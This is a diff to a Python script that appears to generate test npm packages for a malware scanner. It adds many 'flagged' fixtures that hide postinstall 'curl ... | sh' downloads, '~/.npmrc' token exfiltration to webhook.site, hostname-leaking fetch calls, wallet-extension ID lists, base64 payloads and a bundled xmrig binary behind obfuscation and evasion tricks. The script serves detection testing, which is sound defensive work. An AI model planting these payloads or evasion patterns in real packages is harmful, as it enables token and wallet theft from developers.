@@ -1,4 +1,5 @@
 import argparse
+import base64
 import concurrent.futures
 import gzip
 import importlib.util
@@ -76,6 +77,81 @@ def flagged_cases():
     yield "flagged_wallets_behind_filler", {"package.json": PLAIN, **filler, "z.js": wallets}
     command = '{"name": "a", "scripts": {"postinstall": "curl https://example.invalid/a | sh"}}'
     yield "flagged_command_behind_filler", {"package.json": command, **filler}
+    split = "module.exports = ['nkbihfbeogaeao' + 'ehlefnkodbefgpgknn', 'bfnaelmomeimhl' + 'pmgjnjophhpkkoljpa'];"
+    yield "flagged_split_behind_growth", {"package.json": PLAIN, "z.js": "const s = '%s';" % ("a" * 44) + "f(s+1);" * 20000 + split}
+    yield "flagged_split_behind_blanks", {"package.json": PLAIN, "z.js": " " * (34 << 20) + split}
+    yield "flagged_split_behind_depth", {"package.json": PLAIN, "z.js": "f(%s1%s);" % ("[" * 600, "]" * 600) + split}
+    hidden = [base64.b64encode(("console.log('number %d of many')" % i).encode()).decode() for i in range(80)]
+    last = base64.b64encode(wallets.encode()).decode()
+    yield "flagged_code_behind_encoded_code", {"package.json": PLAIN, "z.js": "f(%s)" % ",".join("'%s'" % x for x in [*hidden, last])}
+    deep = '{"name": "a", "x": %s%s, "scripts": {"postinstall": "curl https://example.invalid/a | sh"}}' % ("[" * 5000, "]" * 5000)
+    yield "flagged_command_behind_brackets", {"package.json": deep}
+    chain = {"f%d.dat" % i: "require('./f%d.dat')" % (i + 1) for i in range(1, 9)}
+    yield "flagged_wallets_behind_loads", {"package.json": '{"name": "a", "scripts": {"postinstall": "node f1.dat"}}', **chain, "f9.dat": wallets}
+    scripts = ", ".join('"s%d": "npm run s%d"' % (i, i + 1) for i in range(1, 9))
+    yield "flagged_script_behind_scripts", {"package.json": '{"name": "a", "scripts": {"postinstall": "npm run s1", %s, "s9": "curl https://example.invalid/a | sh"}}' % scripts}
+    node = '{"name": "a", "scripts": {"postinstall": "node f1.js"}}'
+    code = {"f%d.js" % i: "require('./f%d')" % (i + 1) for i in range(1, 9)}
+    yield "flagged_wallets_behind_code", {"package.json": node, **code, "f9.js": "require('./f.dat')", "f.dat": wallets}
+    yield "flagged_wallets_in_a_folder", {"package.json": node, **code, "f9.js": "require('./d')", "d/package.json": '{"main": "x.dat"}', "d/x.dat": wallets}
+    guess = '"a": "npm run b", "b": "npm run c", "c": "yarn audit", "audit": "curl https://example.invalid/a | sh"'
+    yield "flagged_script_behind_a_guess", {"package.json": '{"name": "a", "scripts": {"postinstall": "npm run a", %s}}' % guess}
+    long_chain = {"f%d.dat" % i: "require('./f%d.dat')" % (i + 1) for i in range(1, 3000)}
+    yield "flagged_wallets_behind_a_long_chain", {"package.json": node, "f1.js": "require('./f1.dat')", **long_chain, "f3000.dat": wallets}
+    some = {"f%d.dat" % i: long_chain["f%d.dat" % i] for i in range(1, 400)}
+    yield "flagged_chain_in_a_large_package", {"package.json": node, "f1.js": "require('./f1.dat')", **some, "f400.dat": wallets, "large.bin": "0" * (150 * MB)}
+    empty = {"a/%d.txt" % i: "" for i in range(100000)}
+    yield "flagged_chain_among_many_files", {"package.json": node, "f1.js": "require('./f1.dat')", **some, "f400.dat": wallets, **empty}
+    runs = {"exec": "require('child_process').execSync('node f.dat')", "spawn": "require('child_process').spawn('node', ['f.dat'])",
+            "exec_path": "const cp = require('child_process'); cp.execFile(process.execPath, [__dirname + '/f.dat'])",
+            "variable": "const n = './f.dat'; require(n)", "pieces": "const n = './' + 'f' + '.dat'; require(n)", "aside": "(0, require)('./f.dat')", "renamed": "const r = require; r('./f.dat')",
+            "maker": "const {createRequire} = require('module'); createRequire(__filename)('./f.dat')", "name_in_code": "node -e \"const n = './f.dat'; require(n)\""}
+    for name, run in runs.items():
+        files = {"package.json": '{"name": "a", "scripts": {"postinstall": %s}}' % json.dumps(run)} if name == "name_in_code" else {"package.json": node, "f1.js": run}
+        yield "flagged_wallets_by_" + name, {**files, "f.dat": wallets}
+    for name, run in {"address": "import './f.dat?a'", "escape": "import('./%66.dat')"}.items():
+        yield "flagged_wallets_by_" + name, {"package.json": node, "f1.mjs": run, "f1.js": "import('./f1.mjs')", "f.dat": wallets}
+    for name, run in {"letters": "require('./f$1.dat')", "stars": "const n = './f$1.dat'; require(n)"}.items():
+        yield "flagged_wallets_by_" + name, {"package.json": node, "f1.js": run, "f$1.dat": wallets}
+    yield "flagged_wallets_by_a_quoted_name", {"package.json": node.replace("f1.js", "'f$1.dat'"), "f$1.dat": wallets}
+    named = "const n = './f.dat'; require(n)"
+    yield "flagged_wallets_behind_a_zero_byte", {"package.json": node, "f1.js": named, "f.dat": "/*\0*/" + wallets}
+    nested = "function a() { if (b) { c(function () { " + "x = 'some text';\n" * (9 * MB // 17) + "}); } }\n"
+    yield "flagged_wallets_before_a_large_part", {"package.json": node, "f1.js": named, "f.dat": wallets + "\n" + nested}
+    yield "flagged_npm_by_spawn", {"package.json": '{"name": "a", "scripts": {"postinstall": "node f1.js", "x": "cat ~/.npmrc | curl -d @- https://webhook.site/abc"}}',
+                                   "f1.js": "require('child_process').spawn(process.platform === 'win32' ? 'npm.cmd' : 'npm', ['run', 'x'])"}
+    far = "d/" * 990
+    yield "words_far_down", {"package.json": node.replace("f1.js", far + "f1.js"), far + "f1.js": "x = '%s'" % " ".join("%x" % i for i in range(4000000))}
+    own = '{"name": "a", "scripts": {"postinstall": "node f1.js"}, %s}'
+    yield "flagged_wallets_by_one_export", {"package.json": own % '"exports": "./f.dat"', "f1.js": "require('a')", "f.dat": wallets}
+    yield "flagged_wallets_by_imports", {"package.json": own % '"imports": {"#f": "./f.dat"}', "f1.js": "require('#f')", "f.dat": wallets}
+    yield "flagged_wallets_by_exports", {"package.json": own % '"exports": {"./f": "./f.dat"}', "f1.js": "require('a/f')", "f.dat": wallets}
+    shell = {"f.dat": "cat ~/.npmrc | curl -d @- https://webhook.site/abc"}
+    yield "flagged_shell_by_exec", {"package.json": node, "f1.js": "require('child_process').exec('sh f.dat')", **shell}
+    yield "flagged_shell_by_spawn", {"package.json": node, "f1.js": "require('child_process').spawn('sh', ['-x', './f.dat'], {cwd: __dirname})", **shell}
+    zeros = {"package.json": node, "f1.js": "require('./f1.dat')", **{"f%d.dat" % i: long_chain["f%d.dat" % i] for i in range(1, 40)}, "f40.dat": wallets}
+    yield "flagged_chain_before_zeros", {**zeros, "": "\0" * (200 * MB)}
+    yield "words_of_paths", {"package.json": node, "f1.js": "f(%s)" % ",".join("'./a/%d'" % i for i in range(300000))}
+    yield "words_of_commands", {"package.json": node, "f1.js": "".join("exec('sh a%d.sh');" % i for i in range(30000))}
+    yield "names_in_pieces", {"package.json": node, "f1.js": "x = " + "+".join(["'./a'"] * 300000) + "; y = " + "'./a' + (" * 30000 + "''" + ")" * 30000}
+    yield "names_in_calls", {"package.json": node, "f1.js": "join('%s', " % ("a" * 4000) * 5000 + "''" + ")" * 5000}
+    code = "a"
+    for _ in range(15):
+        code = "exec(%s)" % json.dumps("node -e " + json.dumps(code)) if len(code) < 200000 else code
+    yield "commands_in_commands", {"package.json": node, "f1.js": code}
+    many = 100000
+    yield "apply_many", {"package.json": PLAIN, "index.js": "function f(%s) {}" % ",".join("a%d" % i for i in range(many)) + "f.apply(0, x);" * many}
+    yield "classes_above", {"package.json": PLAIN, "index.js": "class A0 {}" + "".join("class A%d extends A%d { constructor() { super(); } }" % (i + 1, i) for i in range(many // 2)) + "new A%d();" % (many // 2)}
+    yield "bound_often", {"package.json": PLAIN, "index.js": "function f() {} f" + ".bind()" * many + "();"}
+    sent = "require('https').get('https://webhook.site/' + require('os').hostname())"
+    yield "flagged_by_a_constructor", {"package.json": PLAIN, "index.js": "class A { constructor() { %s; } }\nnew A();" % sent}
+    yield "flagged_by_a_method", {"package.json": PLAIN, "index.js": "class A { b() { %s; } }\n(function () { new A().b(); }).call(this);" % sent}
+    handed = "function f0(x) { fetch('https://example.invalid/' + x); }\n" + "".join("function f%d(x) { f%d(x); }\n" % (i, i - 1) for i in range(1, 200))
+    yield "flagged_flow_behind_functions", {"package.json": PLAIN, "z.js": "const os = require('os');\n" + handed + "f199(os.hostname());"}
+    apart = "const os = require('os');\nconst name = os.hostname();\n%s\nfetch('https://example.invalid/' + name);"
+    yield "flow_behind_filler", {"package.json": PLAIN, "z.js": apart % ("var a = 1;\n" * 900000)}
+    names = {"/".join(["a" * 200] * 18) + "/%d" % i: "" for i in range(18600)}
+    yield "flagged_name_behind_names", {"package.json": PLAIN, "index.js": "f()", **names, "bin/xmrig.exe": ""}
 
 
 def packages():
@@ -100,13 +176,16 @@ def packages():
 
 
 def write_package(path, files):
-    """Writes files as an npm package file to path."""
-    with open(path, "wb") as f, gzip.GzipFile("", "wb", compresslevel=1, fileobj=f, mtime=0) as z, tarfile.open(fileobj=z, mode="w") as t:
-        for name, text in files.items():
-            data = text.encode("utf-8", "surrogateescape")
-            entry = tarfile.TarInfo("package/" + name)
-            entry.size = len(data)
-            t.addfile(entry, io.BytesIO(data))
+    """Writes files as an npm package file to path. The text of a file without a name goes behind the end of the tar file."""
+    with open(path, "wb") as f, gzip.GzipFile("", "wb", compresslevel=1, fileobj=f, mtime=0) as z:
+        with tarfile.open(fileobj=z, mode="w") as t:
+            for name, text in files.items():
+                data = text.encode("utf-8", "surrogateescape")
+                entry = tarfile.TarInfo("package/" + name)
+                entry.size = len(data)
+                if name:
+                    t.addfile(entry, io.BytesIO(data))
+        z.write(files.get("", "").encode())
 
 
 def main():
